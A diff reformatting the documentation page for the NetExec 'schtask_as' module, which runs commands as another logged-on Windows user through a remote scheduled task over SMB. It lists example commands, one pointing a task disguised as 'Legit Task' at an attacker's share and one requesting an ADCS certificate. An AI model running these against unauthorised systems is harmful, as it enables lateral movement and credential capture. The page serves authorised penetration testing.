@@ -1,25 +1,29 @@
-# schtask_as
+# `schtask_as`
 
-`Admin-tier` · protocols: `smb` · category: Privilege Escalation
+> Remotely execute a scheduled task as a logged on user
 
-Remotely execute a scheduled task as a logged on user
+<p class="nxc-badges"><span class="nxc-badge nb-admin">Admin</span> <span class="nxc-badge nb-ph-execution">Execution</span> <span class="nxc-badge nb-cat">Privilege Escalation</span> <span class="nxc-badge nb-proto">smb</span></p>
 
-- **Phase:** `execution`
-- **Requires:** admin-cred
-- **Produces:** shell
+| | |
+|---|---|
+| **Access tier** | You have admin-level access |
+| **Phase** | :material-flash: Execution / shells |
+| **Protocols** | `smb` |
+| **Requires** | `admin-cred` |
+| **Produces** | <span class="nxc-badge nb-prod-hot">shell</span> |
 
-## Opsec
+!!! tip "When to use it"
 
-Creates a scheduled task bound to a logged-on user's session (audit events for task creation/run).
+    Runs a command as another logged-on user via a scheduled task, an alternative to impersonate/pi.
 
-## Notes
+!!! note "Opsec / footprint"
 
-Runs a command as another logged-on user via a scheduled task, an alternative to impersonate/pi.
+    Creates a scheduled task bound to a logged-on user's session (audit events for task creation/run).
 
-## Module options
+??? note "Module options (`-o KEY=value`)"
 
-```text
-CMD            Command to execute
+    ```text
+    CMD            Command to execute
 USER           User to execute command as
 BINARY         OPTIONAL: Upload the binary to be executed by CMD
 TASK           OPTIONAL: Set a name for the scheduled task name
@@ -35,12 +39,18 @@ nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD=who
 nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD='bin.exe --option' BINARY=bin.exe
 nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD='dir \\<attacker-ip>\pwn' TASK='Legit Task' SILENTCOMMAND='True'
 nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD=certreq CA='ADCS\whiteflag-ADCS-CA' TEMPLATE=User
-```
+    ```
 
-## Example
+## Usage
 
 ```bash
-nxc smb <target> -u user -p pass -M schtask_as
+nxc smb <target> -u <user> -p <pass> -M schtask_as
 ```
 
-Source: `nxc/modules/schtask_as.py` (252 lines)
+## See also
+
+[`smb` protocol](../protocols/smb.md) · [Methodology / kill-chain](../methodology/index.md)
+
+---
+
+<small>Source: `nxc/modules/schtask_as.py` (252 lines)</small>
